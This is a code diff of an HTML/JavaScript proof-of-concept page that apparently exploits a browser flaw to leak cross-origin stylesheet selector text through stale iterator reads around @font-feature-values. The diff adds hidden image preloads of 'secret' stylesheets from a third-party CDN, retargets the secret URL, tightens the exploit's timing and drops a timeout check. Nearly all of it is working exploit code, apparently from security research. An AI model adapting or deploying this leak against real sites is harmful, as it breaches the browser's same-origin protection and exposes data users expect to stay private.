@@ -4,6 +4,8 @@
 @font-feature-values FV { @styleset { a: 1; b: 2; c: 3; } }
 </style>
 </head><body>
+<img id="hold1" style="display:none" src="https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret.css">
+<img id="hold2" style="display:none" src="https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret2.css">
 <div id="bnr" style="font:700 26px monospace;background:#000;color:#fff;padding:8px;white-space:pre-wrap;min-height:60px">XORIGIN-BOOT</div>
 <pre id="log" style="font:13px monospace;white-space:pre-wrap"></pre>
 <script>
@@ -13,7 +15,7 @@
 //          (JS cannot read its rules: sheet.cssRules = SecurityError)
 // Phase C: stale iterator reads - foreign tokens sk<n>_<i> = leaked
 //          cross-origin selector text
-var SECRET_URL = "https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret2.css";
+var SECRET_URL = "https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret.css";
 var out = { entries: [], leak: [], cssReadable: "unknown", errors: [] };
 function banner(t) { document.getElementById("bnr").textContent = t; }
 function publish() {
@@ -69,9 +71,9 @@ function phaseA() {
       if (m) out.leak.push(m.join(","));
     }
     publish();
-  }, 350);
+  }, 120);
 }
-pre.addEventListener("load", function () { setTimeout(phaseA, 50); });
+pre.addEventListener("load", function () { phaseA(); });
 pre.addEventListener("error", function () { banner("XORIGIN-PRELOAD-FAIL"); });
-setTimeout(function () { if (!window.__LAB_RESULT) banner("XORIGN-TIMEOUT"); }, 8000);
+
 </script></body></html>
